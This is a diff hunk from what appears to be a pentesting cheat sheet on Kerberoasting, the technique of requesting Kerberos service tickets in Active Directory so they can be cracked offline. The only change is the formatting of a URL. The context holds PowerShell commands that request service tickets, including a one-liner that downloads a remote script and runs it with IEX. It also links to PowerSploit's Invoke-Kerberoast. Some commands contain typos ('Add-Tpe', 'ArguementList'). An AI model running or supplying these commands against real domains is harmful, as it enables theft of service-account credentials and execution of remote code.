@@ -353,7 +353,7 @@ Kerberoasting
     * Single target
       * \>powershell Add-Tpe -AssemblyName System.IdentityModel; New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArguementList “HTTP/\[hostname].\[domain].local”
     * All User tickets
-      * \>powershell Add-Tpe -AssemblyName System.IdentityModel; IEX (New-Object Net.WebClient).DownloadString("https\://githubusercontent\.com/nidem/kerberoast/master/GetUserSPNs.ps1") | ForEach-Object {try{New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArguementList $\_.ServicePrincipalName}catch{}
+      * \>powershell Add-Tpe -AssemblyName System.IdentityModel; IEX (New-Object Net.WebClient).DownloadString("`https://githubusercontent.com/nidem/kerberoast/master/GetUserSPNs.ps1`") | ForEach-Object {try{New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArguementList $\_.ServicePrincipalName}catch{}
     * &#x20;And the powersploit tool to automate this!
       * [https://powersploit.readthedocs.io/en/latest/Recon/Invoke-Kerberoast/](https://powersploit.readthedocs.io/en/latest/Recon/Invoke-Kerberoast/)
     * Now we have our tickets imported into memory and we need to extract them.
